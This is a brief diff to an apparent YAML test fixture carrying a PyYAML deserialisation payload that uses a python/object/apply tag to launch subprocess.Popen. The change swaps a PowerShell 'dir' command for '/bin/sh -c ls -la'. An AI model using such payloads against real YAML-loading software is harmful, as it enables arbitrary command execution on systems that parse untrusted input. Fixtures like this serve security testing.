@@ -3,7 +3,7 @@
 # listitems: !!str '!!python/object/apply:subprocess.Popen [["powershell", "-Command", "dir"]]'
 
 - !!python/object/new:yaml.MappingNode
-  listitems: !!str '!!python/object/apply:subprocess.Popen [["PowerShell", "-Command", "dir"]]'
+  listitems: !!str '!!python/object/apply:subprocess.Popen [["/bin/sh", "-c", "ls -la"]]'
   state:
     tag: !!str hacked
     value: !!str hacked
